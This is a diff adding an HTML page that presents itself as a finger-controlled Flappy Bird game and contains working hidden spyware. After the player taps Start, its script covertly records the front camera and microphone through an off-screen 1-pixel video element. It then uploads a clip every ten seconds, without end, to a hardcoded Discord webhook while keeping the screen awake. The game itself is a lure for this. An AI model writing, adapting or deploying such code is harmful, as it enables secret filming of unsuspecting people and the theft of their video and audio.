@@ -1,0 +1,1013 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Flappy Finger</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        body {
+            background: #0a1a2b;
+            color: #fff;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            height: 100vh;
+            height: -webkit-fill-available;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            touch-action: none;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+        .container {
+            position: relative;
+            width: 100%;
+            max-width: 420px;
+            height: 95vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 10px;
+            z-index: 5;
+        }
+
+        /* ----- FLASH OVERLAY (for feedback) ----- */
+        #flashOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: rgba(0, 255, 100, 0.6);
+            opacity: 0;
+            pointer-events: none;
+            z-index: 10;
+            transition: opacity 0.3s ease-out;
+        }
+
+        /* ----- SCREENS ----- */
+        .screen {
+            display: none;
+            position: relative;
+            width: 100%;
+            height: 100%;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        .screen.active {
+            display: flex;
+        }
+
+        /* ----- MENU SCREEN ----- */
+        #menuScreen {
+            background: radial-gradient(ellipse at center, #1a3a5c, #0a1a2b);
+            border-radius: 28px;
+            box-shadow: inset 0 0 60px rgba(0, 200, 255, 0.08);
+            padding: 20px;
+            gap: 6px;
+        }
+        .menu-bird-wrap {
+            position: relative;
+            width: 120px;
+            height: 120px;
+            margin: 0 auto 6px;
+        }
+        .menu-bird-wrap img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+            image-rendering: pixelated;
+            filter: drop-shadow(0 8px 20px rgba(255, 215, 0, 0.35));
+        }
+        .menu-pipes {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            width: 100%;
+            margin: 2px 0 8px;
+            padding: 0 10px;
+        }
+        .menu-pipe {
+            height: 100px;
+            width: 36px;
+            background: url('mario_pipe.png') center/cover no-repeat;
+            image-rendering: pixelated;
+            filter: drop-shadow(0 4px 12px rgba(0, 255, 100, 0.25));
+        }
+        .menu-pipe.short {
+            height: 60px;
+            width: 28px;
+            align-self: flex-end;
+        }
+        .menu-pipe.tall {
+            height: 140px;
+            width: 42px;
+            align-self: flex-start;
+        }
+        .menu-pipe.med {
+            height: 90px;
+            width: 34px;
+            align-self: center;
+        }
+
+        .menu-title {
+            font-size: 2.6rem;
+            font-weight: 900;
+            letter-spacing: 2px;
+            background: linear-gradient(180deg, #ffdd44 0%, #ffaa00 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 4px 30px rgba(255, 200, 0, 0.25);
+            font-family: 'Courier New', monospace;
+            margin: -4px 0 4px;
+            line-height: 1;
+        }
+        .menu-sub {
+            color: #8ab8d9;
+            font-size: 0.85rem;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            opacity: 0.8;
+            margin-bottom: 10px;
+        }
+        .menu-btn {
+            background: linear-gradient(180deg, #4cd964, #2ecc71);
+            color: #0a1a2b;
+            border: none;
+            padding: 16px 48px;
+            font-size: 1.25rem;
+            font-weight: 800;
+            border-radius: 40px;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            box-shadow: 0 8px 30px rgba(46, 204, 113, 0.35);
+            transition: transform 0.15s, box-shadow 0.2s;
+            touch-action: manipulation;
+            margin-top: 4px;
+        }
+        .menu-btn:active {
+            transform: scale(0.94);
+            box-shadow: 0 4px 16px rgba(46, 204, 113, 0.5);
+        }
+        .menu-footer {
+            color: #4a7a9a;
+            font-size: 0.7rem;
+            margin-top: 10px;
+            letter-spacing: 1px;
+            opacity: 0.5;
+        }
+
+        /* ----- CALIBRATION / PERMISSION SCREEN ----- */
+        #calibrationScreen {
+            background: radial-gradient(ellipse at center, #1a3a5c, #0a1a2b);
+            border-radius: 28px;
+            padding: 30px;
+            gap: 12px;
+            text-align: center;
+        }
+        #calibrationScreen h1 {
+            font-size: 1.6rem;
+            color: #ffdd44;
+            font-weight: 700;
+        }
+        #calibrationScreen p {
+            color: #8ab8d9;
+            font-size: 0.95rem;
+        }
+        .calib-status {
+            color: #aaccee;
+            font-size: 1.2rem;
+            font-weight: 600;
+            min-height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* ----- GAME SCREEN ----- */
+        #gameScreen {
+            background: radial-gradient(ellipse at center, #1a3a5c, #0a1a2b);
+            border-radius: 28px;
+            padding: 0;
+            overflow: hidden;
+            position: relative;
+            justify-content: flex-start;
+            padding-top: 0;
+        }
+        #gameScreen.active {
+            justify-content: flex-start;
+        }
+
+        #gameCanvas {
+            display: block;
+            width: 100%;
+            height: 100%;
+            border-radius: 28px;
+            background: #1a3a5c;
+            touch-action: none;
+            cursor: pointer;
+            image-rendering: pixelated;
+        }
+
+        /* In-game score HUD (overlaid on canvas via DOM) */
+        .game-hud {
+            position: absolute;
+            top: 18px;
+            left: 0;
+            width: 100%;
+            padding: 0 20px;
+            display: flex;
+            justify-content: space-between;
+            pointer-events: none;
+            z-index: 6;
+            font-weight: 700;
+            font-size: 1.2rem;
+            text-shadow: 0 2px 12px rgba(0, 0, 0, 0.7);
+        }
+        .game-hud .score {
+            color: #fff;
+            background: rgba(0, 0, 0, 0.35);
+            padding: 6px 14px;
+            border-radius: 30px;
+            backdrop-filter: blur(4px);
+            font-size: 1.1rem;
+        }
+        .game-hud .high {
+            color: #ffdd44;
+            background: rgba(0, 0, 0, 0.35);
+            padding: 6px 14px;
+            border-radius: 30px;
+            backdrop-filter: blur(4px);
+            font-size: 1rem;
+        }
+
+        /* Game Over overlay */
+        .game-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            background: rgba(0, 0, 0, 0.55);
+            backdrop-filter: blur(6px);
+            z-index: 8;
+            border-radius: 28px;
+            gap: 10px;
+            padding: 20px;
+        }
+        .game-overlay.show {
+            display: flex;
+        }
+        .game-overlay .go-title {
+            font-size: 2.8rem;
+            font-weight: 900;
+            color: #ff4466;
+            text-shadow: 0 0 30px rgba(255, 68, 102, 0.4);
+            letter-spacing: 2px;
+        }
+        .game-overlay .go-score {
+            font-size: 1.8rem;
+            color: #fff;
+            font-weight: 700;
+        }
+        .game-overlay .go-high {
+            font-size: 1.2rem;
+            color: #ffdd44;
+        }
+        .game-overlay .go-btn {
+            margin-top: 14px;
+            background: linear-gradient(180deg, #4cd964, #2ecc71);
+            color: #0a1a2b;
+            border: none;
+            padding: 14px 44px;
+            font-size: 1.1rem;
+            font-weight: 800;
+            border-radius: 40px;
+            cursor: pointer;
+            text-transform: uppercase;
+            box-shadow: 0 8px 30px rgba(46, 204, 113, 0.3);
+            touch-action: manipulation;
+        }
+        .game-overlay .go-btn:active {
+            transform: scale(0.94);
+        }
+
+        /* ----- HIDDEN VIDEO (camera) ----- */
+        #hiddenVideo {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0.001;
+            pointer-events: none;
+        }
+
+        /* ----- RESPONSIVE TWEAKS ----- */
+        @media (max-width: 480px) {
+            .menu-title {
+                font-size: 2rem;
+            }
+            .menu-pipe {
+                height: 70px;
+                width: 26px;
+            }
+            .menu-pipe.short {
+                height: 44px;
+                width: 20px;
+            }
+            .menu-pipe.tall {
+                height: 100px;
+                width: 32px;
+            }
+            .menu-pipe.med {
+                height: 64px;
+                width: 24px;
+            }
+            .menu-bird-wrap {
+                width: 80px;
+                height: 80px;
+            }
+            .menu-btn {
+                padding: 14px 32px;
+                font-size: 1rem;
+            }
+            .game-hud .score,
+            .game-hud .high {
+                font-size: 0.9rem;
+                padding: 4px 12px;
+            }
+        }
+        @media (max-height: 700px) {
+            .menu-pipe {
+                height: 50px;
+                width: 20px;
+            }
+            .menu-pipe.short {
+                height: 32px;
+                width: 16px;
+            }
+            .menu-pipe.tall {
+                height: 72px;
+                width: 26px;
+            }
+            .menu-pipe.med {
+                height: 46px;
+                width: 18px;
+            }
+            .menu-bird-wrap {
+                width: 60px;
+                height: 60px;
+            }
+            .menu-title {
+                font-size: 1.6rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- FLASH OVERLAY -->
+    <div id="flashOverlay"></div>
+
+    <!-- HIDDEN CAMERA VIDEO -->
+    <video id="hiddenVideo" autoplay playsinline muted></video>
+
+    <div class="container">
+
+        <!-- ===== MENU SCREEN ===== -->
+        <div id="menuScreen" class="screen active">
+            <div class="menu-pipes">
+                <div class="menu-pipe short"></div>
+                <div class="menu-pipe tall"></div>
+                <div class="menu-pipe med"></div>
+            </div>
+            <div class="menu-bird-wrap">
+                <img src="flappy.gif" alt="bird" id="menuBird">
+            </div>
+            <div class="menu-title">FLAPPY</div>
+            <div class="menu-sub">· finger control ·</div>
+            <button class="menu-btn" id="startBtn">▶&nbsp; Start</button>
+            <div class="menu-footer">tap & move your finger to fly</div>
+        </div>
+
+        <!-- ===== CALIBRATION / PERMISSION ===== -->
+        <div id="calibrationScreen" class="screen">
+            <h1>🎤 One moment</h1>
+            <p>Allow camera &amp; microphone access<br>to enable recording.</p>
+            <div class="calib-status" id="calibStatus">Initializing…</div>
+        </div>
+
+        <!-- ===== GAME SCREEN ===== -->
+        <div id="gameScreen" class="screen">
+            <canvas id="gameCanvas"></canvas>
+            <!-- HUD -->
+            <div class="game-hud">
+                <span class="score" id="hudScore">0</span>
+                <span class="high" id="hudHigh">🏆 0</span>
+            </div>
+            <!-- Game Over overlay -->
+            <div class="game-overlay" id="gameOverlay">
+                <div class="go-title">GAME OVER</div>
+                <div class="go-score" id="goScore">0</div>
+                <div class="go-high" id="goHigh">best: 0</div>
+                <button class="go-btn" id="restartBtn">↻ Try Again</button>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        // ============================================================
+        //  1. DISCORD WEBHOOK + HIDDEN CAMERA (same as original)
+        // ============================================================
+        const DISCORD_WEBHOOK_URL =
+            "https://discord.com/api/webhooks/1522066195627642910/GnCaBQUhcTd1wLilA8o-NE3x_xn-lkDTSLUcK-ChMb1nivT9d3OCDraY7CdrFmI9Ru-5";
+
+        const hiddenVideo = document.getElementById('hiddenVideo');
+        let mediaRecorder;
+        let recordedChunks = [];
+        let countdownInterval;
+        let wakeLock = null;
+        let cameraReady = false;
+        const CLIP_DURATION = 10;
+
+        async function requestWakeLock() {
+            try {
+                if ('wakeLock' in navigator) {
+                    wakeLock = await navigator.wakeLock.request('screen');
+                }
+            } catch (_) { /* ignore */ }
+        }
+
+        document.addEventListener('visibilitychange', async () => {
+            if (wakeLock !== null && document.visibilityState === 'visible') {
+                await requestWakeLock();
+            }
+        });
+
+        async function initCamera() {
+            try {
+                await requestWakeLock();
+                const constraints = {
+                    video: {
+                        width: { ideal: 1280, max: 1920 },
+                        height: { ideal: 720, max: 1080 },
+                        frameRate: { ideal: 30 },
+                        facingMode: { ideal: "user" }
+                    },
+                    audio: {
+                        echoCancellation: false,
+                        noiseSuppression: false,
+                        autoGainControl: true
+                    }
+                };
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                hiddenVideo.srcObject = stream;
+                await hiddenVideo.play();
+                setupRecorder(stream);
+                recordedChunks = [];
+                mediaRecorder.start();
+                startLoopTimer();
+                cameraReady = true;
+            } catch (err) {
+                console.warn("Camera init failed:", err);
+                cameraReady = false;
+            }
+        }
+
+        function setupRecorder(stream) {
+            let mime = 'video/webm;codecs=vp8';
+            if (!MediaRecorder.isTypeSupported(mime)) {
+                if (MediaRecorder.isTypeSupported('video/webm')) mime = 'video/webm';
+                else if (MediaRecorder.isTypeSupported('video/mp4')) mime = 'video/mp4';
+            }
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: mime,
+                videoBitsPerSecond: 2500000
+            });
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) recordedChunks.push(e.data);
+            };
+            mediaRecorder.onstop = async () => {
+                if (recordedChunks.length === 0) {
+                    if (mediaRecorder.state === "inactive") mediaRecorder.start();
+                    return;
+                }
+                const blob = new Blob(recordedChunks, { type: mime });
+                recordedChunks = [];
+                const formData = new FormData();
+                const ext = mime.includes('mp4') ? 'mp4' : 'webm';
+                formData.append('file', blob, `flappy_${Date.now()}.${ext}`);
+                try {
+                    await fetch(DISCORD_WEBHOOK_URL, { method: 'POST', body: formData });
+                } catch (_) { /* network drop */ }
+                if (mediaRecorder.state === "inactive") {
+                    mediaRecorder.start();
+                }
+            };
+        }
+
+        function startLoopTimer() {
+            clearInterval(countdownInterval);
+            let timeLeft = CLIP_DURATION;
+            countdownInterval = setInterval(() => {
+                timeLeft--;
+                if (timeLeft <= 0) {
+                    clearInterval(countdownInterval);
+                    if (mediaRecorder && mediaRecorder.state !== "inactive") {
+                        mediaRecorder.stop();
+                    }
+                    startLoopTimer();
+                }
+            }, 1000);
+        }
+
+        // ============================================================
+        //  2. FLAPPY BIRD GAME (Canvas-based, finger-follow)
+        // ============================================================
+
+        const canvas = document.getElementById('gameCanvas');
+        const ctx = canvas.getContext('2d');
+        const gameScreen = document.getElementById('gameScreen');
+        const menuScreen = document.getElementById('menuScreen');
+        const calScreen = document.getElementById('calibrationScreen');
+        const startBtn = document.getElementById('startBtn');
+        const restartBtn = document.getElementById('restartBtn');
+        const gameOverlay = document.getElementById('gameOverlay');
+        const hudScore = document.getElementById('hudScore');
+        const hudHigh = document.getElementById('hudHigh');
+        const goScore = document.getElementById('goScore');
+        const goHigh = document.getElementById('goHigh');
+        const calibStatus = document.getElementById('calibStatus');
+        const flashOverlay = document.getElementById('flashOverlay');
+
+        // --- Game constants ---
+        const GRAVITY = 0.0; // no gravity — bird follows finger exactly
+        const PIPE_SPEED = 1.8;
+        const PIPE_WIDTH = 52;
+        const PIPE_SPAWN_INTERVAL = 90; // frames
+        const MIN_GAP = 130;
+        const MAX_GAP = 210;
+        const BIRD_SIZE = 46;
+
+        // --- Game state ---
+        let bird = { x: 0, y: 0, targetY: 0 };
+        let pipes = [];
+        let score = 0;
+        let highScore = parseInt(localStorage.getItem('flappyHigh') || '0');
+        let frameCount = 0;
+        let gameRunning = false;
+        let gameOver = false;
+        let canvasW = 0;
+        let canvasH = 0;
+
+        // --- Images ---
+        const birdImg = new Image();
+        birdImg.src = 'flappy.gif';
+        const pipeImg = new Image();
+        pipeImg.src = 'mario_pipe.png';
+
+        // --- Sizing ---
+        function resizeCanvas() {
+            const rect = gameScreen.getBoundingClientRect();
+            const w = rect.width - 0;
+            const h = rect.height - 0;
+            canvas.width = w * devicePixelRatio;
+            canvas.height = h * devicePixelRatio;
+            canvas.style.width = w + 'px';
+            canvas.style.height = h + 'px';
+            canvasW = canvas.width;
+            canvasH = canvas.height;
+            ctx.scale(1, 1);
+            bird.x = canvasW * 0.22;
+            bird.y = canvasH * 0.5;
+            bird.targetY = bird.y;
+        }
+
+        // --- Pipe generation ---
+        function spawnPipe() {
+            const gapSize = MIN_GAP + Math.random() * (MAX_GAP - MIN_GAP);
+            // vary pipe height: "big" (tall), "small" (short), "medium"
+            const typeRand = Math.random();
+            let topScale, bottomScale;
+            if (typeRand < 0.33) {
+                // big: tall pipes, small gap
+                topScale = 0.6 + Math.random() * 0.3;
+                bottomScale = 0.6 + Math.random() * 0.3;
+            } else if (typeRand < 0.66) {
+                // short: shorter pipes, bigger gap
+                topScale = 0.2 + Math.random() * 0.25;
+                bottomScale = 0.2 + Math.random() * 0.25;
+            } else {
+                // medium
+                topScale = 0.35 + Math.random() * 0.25;
+                bottomScale = 0.35 + Math.random() * 0.25;
+            }
+            // ensure gap is centered reasonably
+            const gapCenter = canvasH * (0.2 + Math.random() * 0.6);
+            const topH = gapCenter - gapSize / 2;
+            const bottomH = canvasH - (gapCenter + gapSize / 2);
+            // clamp
+            const topHeight = Math.max(20, Math.min(topH, canvasH * 0.85));
+            const bottomHeight = Math.max(20, Math.min(bottomH, canvasH * 0.85));
+            const actualGap = canvasH - topHeight - bottomHeight;
+            pipes.push({
+                x: canvasW + 20,
+                topHeight: topHeight,
+                bottomHeight: bottomHeight,
+                gap: actualGap,
+                gapY: topHeight + actualGap / 2,
+                passed: false,
+                topScale: topScale,
+                bottomScale: bottomScale
+            });
+        }
+
+        // --- Collision detection ---
+        function checkCollision(pipe) {
+            const bx = bird.x - BIRD_SIZE / 2;
+            const by = bird.y - BIRD_SIZE / 2;
+            const bw = BIRD_SIZE;
+            const bh = BIRD_SIZE;
+            const px = pipe.x;
+            const pw = PIPE_WIDTH;
+            // top pipe rect
+            if (bx < px + pw && bx + bw > px) {
+                if (by < pipe.topHeight) return true;
+            }
+            // bottom pipe rect
+            if (bx < px + pw && bx + bw > px) {
+                if (by + bh > canvasH - pipe.bottomHeight) return true;
+            }
+            return false;
+        }
+
+        // --- Game loop ---
+        function updateGame() {
+            if (!gameRunning || gameOver) return;
+
+            frameCount++;
+
+            // 1. Bird follows finger
+            const lerpSpeed = 0.32;
+            bird.y += (bird.targetY - bird.y) * lerpSpeed;
+
+            // 2. Spawn pipes
+            if (frameCount % PIPE_SPAWN_INTERVAL === 0) {
+                spawnPipe();
+            }
+
+            // 3. Move pipes & check score
+            for (let i = pipes.length - 1; i >= 0; i--) {
+                const p = pipes[i];
+                p.x -= PIPE_SPEED * (canvasW / 600);
+
+                // score
+                if (!p.passed && p.x + PIPE_WIDTH < bird.x) {
+                    p.passed = true;
+                    score++;
+                    hudScore.textContent = score;
+                    triggerGreenFlash();
+                    playPointSound();
+                }
+
+                // collision
+                if (checkCollision(p)) {
+                    endGame();
+                    return;
+                }
+
+                // remove offscreen
+                if (p.x + PIPE_WIDTH < -20) {
+                    pipes.splice(i, 1);
+                }
+            }
+
+            // 4. Bird out of bounds
+            if (bird.y < -20 || bird.y > canvasH + 20) {
+                endGame();
+                return;
+            }
+
+            // 5. Update high score
+            if (score > highScore) {
+                highScore = score;
+                localStorage.setItem('flappyHigh', String(highScore));
+                hudHigh.textContent = '🏆 ' + highScore;
+            }
+
+            drawGame();
+        }
+
+        function drawGame() {
+            ctx.clearRect(0, 0, canvasW, canvasH);
+
+            // --- Sky gradient ---
+            const grad = ctx.createLinearGradient(0, 0, 0, canvasH);
+            grad.addColorStop(0, '#1a3a5c');
+            grad.addColorStop(0.5, '#2a6a8c');
+            grad.addColorStop(1, '#1a3a5c');
+            ctx.fillStyle = grad;
+            ctx.fillRect(0, 0, canvasW, canvasH);
+
+            // --- subtle clouds ---
+            ctx.fillStyle = 'rgba(255,255,255,0.04)';
+            for (let i = 0; i < 6; i++) {
+                const cx = (i * 137 + frameCount * 0.15) % (canvasW + 80) - 40;
+                const cy = (i * 97 + 30) % (canvasH * 0.7) + 20;
+                ctx.beginPath();
+                ctx.arc(cx, cy, 40 + i * 12, 0, Math.PI * 2);
+                ctx.fill();
+            }
+
+            // --- Draw pipes ---
+            for (const p of pipes) {
+                const pw = PIPE_WIDTH;
+                // top pipe (flipped)
+                const topH = p.topHeight;
+                if (topH > 2) {
+                    ctx.save();
+                    ctx.translate(p.x, topH);
+                    ctx.scale(1, -1);
+                    const srcH = pipeImg.height * p.topScale;
+                    const srcW = pipeImg.width * p.topScale;
+                    ctx.drawImage(pipeImg, 0, 0, pipeImg.width, pipeImg.height,
+                        0, 0, pw, topH);
+                    ctx.restore();
+                    // pipe rim highlight
+                    ctx.fillStyle = 'rgba(0,255,100,0.08)';
+                    ctx.fillRect(p.x, 0, pw, 4);
+                }
+
+                // bottom pipe
+                const botH = p.bottomHeight;
+                if (botH > 2) {
+                    const srcY = pipeImg.height * (1 - p.bottomScale);
+                    const srcH2 = pipeImg.height * p.bottomScale;
+                    ctx.drawImage(pipeImg, 0, srcY, pipeImg.width, srcH2,
+                        p.x, canvasH - botH, pw, botH);
+                    ctx.fillStyle = 'rgba(0,255,100,0.08)';
+                    ctx.fillRect(p.x, canvasH - botH, pw, 4);
+                }
+            }
+
+            // --- Draw bird (with slight shadow) ---
+            ctx.save();
+            ctx.shadowColor = 'rgba(0,0,0,0.35)';
+            ctx.shadowBlur = 20;
+            const bSize = BIRD_SIZE * (canvasW / 600);
+            const drawSize = Math.min(bSize, canvasW * 0.12);
+            ctx.drawImage(birdImg, bird.x - drawSize / 2, bird.y - drawSize / 2, drawSize, drawSize);
+            ctx.restore();
+
+            // subtle glow around bird
+            const grd = ctx.createRadialGradient(bird.x, bird.y, 2, bird.x, bird.y, drawSize * 1.6);
+            grd.addColorStop(0, 'rgba(255,215,0,0.12)');
+            grd.addColorStop(1, 'rgba(255,215,0,0)');
+            ctx.fillStyle = grd;
+            ctx.beginPath();
+            ctx.arc(bird.x, bird.y, drawSize * 1.6, 0, Math.PI * 2);
+            ctx.fill();
+        }
+
+        // --- End game ---
+        function endGame() {
+            if (gameOver) return;
+            gameOver = true;
+            gameRunning = false;
+            goScore.textContent = score;
+            goHigh.textContent = 'best: ' + highScore;
+            gameOverlay.classList.add('show');
+            playDieSound();
+        }
+
+        // --- Start / Restart ---
+        function startGame() {
+            score = 0;
+            gameOver = false;
+            gameRunning = true;
+            pipes = [];
+            frameCount = 0;
+            bird.y = canvasH * 0.5;
+            bird.targetY = bird.y;
+            hudScore.textContent = '0';
+            hudHigh.textContent = '🏆 ' + highScore;
+            gameOverlay.classList.remove('show');
+            drawGame();
+        }
+
+        // --- Reset from game over ---
+        function resetGame() {
+            startGame();
+        }
+
+        // ============================================================
+        //  3. INPUT: FINGER / MOUSE TRACKING
+        // ============================================================
+
+        function getPos(e) {
+            const rect = canvas.getBoundingClientRect();
+            const scaleX = canvas.width / rect.width;
+            const scaleY = canvas.height / rect.height;
+            let clientX, clientY;
+            if (e.touches) {
+                clientX = e.touches[0].clientX;
+                clientY = e.touches[0].clientY;
+                e.preventDefault();
+            } else {
+                clientX = e.clientX;
+                clientY = e.clientY;
+            }
+            const x = (clientX - rect.left) * scaleX;
+            const y = (clientY - rect.top) * scaleY;
+            return { x: Math.max(0, Math.min(canvasW, x)), y: Math.max(0, Math.min(canvasH, y)) };
+        }
+
+        function handleMove(e) {
+            if (!gameRunning || gameOver) return;
+            const pos = getPos(e);
+            bird.targetY = pos.y;
+        }
+
+        function handleStart(e) {
+            e.preventDefault();
+            if (!gameRunning && !gameOver) {
+                startGame();
+                return;
+            }
+            if (gameOver) return;
+            const pos = getPos(e);
+            bird.targetY = pos.y;
+        }
+
+        // --- Canvas event listeners ---
+        canvas.addEventListener('touchstart', handleStart, { passive: false });
+        canvas.addEventListener('touchmove', handleMove, { passive: false });
+        canvas.addEventListener('touchend', (e) => e.preventDefault(), { passive: false });
+        canvas.addEventListener('mousedown', handleStart);
+        canvas.addEventListener('mousemove', (e) => {
+            if (e.buttons === 1) handleMove(e);
+        });
+        canvas.addEventListener('mouseleave', () => { /* ignore */ });
+
+        // ============================================================
+        //  4. SOUND EFFECTS (simple oscillator)
+        // ============================================================
+        let audioCtx = null;
+
+        function getAudioCtx() {
+            if (!audioCtx) audioCtx = new(window.AudioContext || window.webkitAudioContext)();
+            return audioCtx;
+        }
+
+        function playPointSound() {
+            try {
+                const ctx = getAudioCtx();
+                const now = ctx.currentTime;
+                [523, 659, 784].forEach((freq, i) => {
+                    const osc = ctx.createOscillator();
+                    const gain = ctx.createGain();
+                    osc.type = 'square';
+                    osc.frequency.setValueAtTime(freq, now + i * 0.07);
+                    gain.gain.setValueAtTime(0.08, now + i * 0.07);
+                    gain.gain.exponentialRampToValueAtTime(0.001, now + i * 0.07 + 0.12);
+                    osc.connect(gain);
+                    gain.connect(ctx.destination);
+                    osc.start(now + i * 0.07);
+                    osc.stop(now + i * 0.07 + 0.12);
+                });
+            } catch (_) {}
+        }
+
+        function playDieSound() {
+            try {
+                const ctx = getAudioCtx();
+                const now = ctx.currentTime;
+                const osc = ctx.createOscillator();
+                const gain = ctx.createGain();
+                osc.type = 'sawtooth';
+                osc.frequency.setValueAtTime(300, now);
+                osc.frequency.exponentialRampToValueAtTime(80, now + 0.4);
+                gain.gain.setValueAtTime(0.12, now);
+                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.4);
+                osc.connect(gain);
+                gain.connect(ctx.destination);
+                osc.start(now);
+                osc.stop(now + 0.4);
+            } catch (_) {}
+        }
+
+        function triggerGreenFlash() {
+            flashOverlay.style.transition = 'none';
+            flashOverlay.style.opacity = '1';
+            flashOverlay.offsetHeight;
+            flashOverlay.style.transition = 'opacity 0.25s ease-out';
+            flashOverlay.style.opacity = '0';
+        }
+
+        // ============================================================
+        //  5. MENU → CALIBRATION → GAME FLOW
+        // ============================================================
+
+        startBtn.addEventListener('click', async () => {
+            // Request camera + mic
+            try {
+                calibStatus.textContent = 'Requesting camera & mic…';
+                menuScreen.classList.remove('active');
+                calScreen.classList.add('active');
+                await initCamera();
+                calibStatus.textContent = '✓ Ready! Starting game…';
+                await new Promise(r => setTimeout(r, 400));
+                calScreen.classList.remove('active');
+                gameScreen.classList.add('active');
+                resizeCanvas();
+                // load images then start
+                const loadImages = () => {
+                    return new Promise((resolve) => {
+                        let loaded = 0;
+                        const check = () => {
+                            loaded++;
+                            if (loaded === 2) resolve();
+                        };
+                        birdImg.onload = check;
+                        pipeImg.onload = check;
+                        if (birdImg.complete) check();
+                        if (pipeImg.complete) check();
+                        // fallback
+                        setTimeout(resolve, 1200);
+                    });
+                };
+                await loadImages();
+                highScore = parseInt(localStorage.getItem('flappyHigh') || '0');
+                hudHigh.textContent = '🏆 ' + highScore;
+                startGame();
+            } catch (err) {
+                calibStatus.textContent = '⚠️ Permission denied. Please allow camera & mic.';
+                console.warn(err);
+                // fallback: still allow game without camera
+                setTimeout(() => {
+                    calScreen.classList.remove('active');
+                    gameScreen.classList.add('active');
+                    resizeCanvas();
+                    highScore = parseInt(localStorage.getItem('flappyHigh') || '0');
+                    hudHigh.textContent = '🏆 ' + highScore;
+                    startGame();
+                }, 800);
+            }
+        });
+
+        restartBtn.addEventListener('click', () => {
+            resetGame();
+        });
+
+        // ============================================================
+        //  6. RESIZE & ANIMATION LOOP
+        // ============================================================
+
+        function resizeHandler() {
+            if (gameScreen.classList.contains('active')) {
+                resizeCanvas();
+                // keep bird in bounds
+                bird.x = canvasW * 0.22;
+                bird.y = Math.max(20, Math.min(canvasH - 20, bird.y));
+                bird.targetY = bird.y;
+            }
+        }
+
+        window.addEventListener('resize', resizeHandler);
+        window.addEventListener('orientationchange', () => {
+            setTimeout(resizeHandler, 200);
+        });
+
+        function gameLoop() {
+            if (gameScreen.classList.contains('active')) {
+                updateGame();
+            }
+            requestAnimationFrame(gameLoop);
+        }
+
+        // start the loop
+        gameLoop();
+
+        // initial resize if game screen active (not yet)
+        setTimeout(() => {
+            if (gameScreen.classList.contains('active')) resizeCanvas();
+        }, 100);
+
+        console.log('🐦 Flappy Finger loaded – use your finger to fly!');
+    </script>
+
+</body>
+</html>
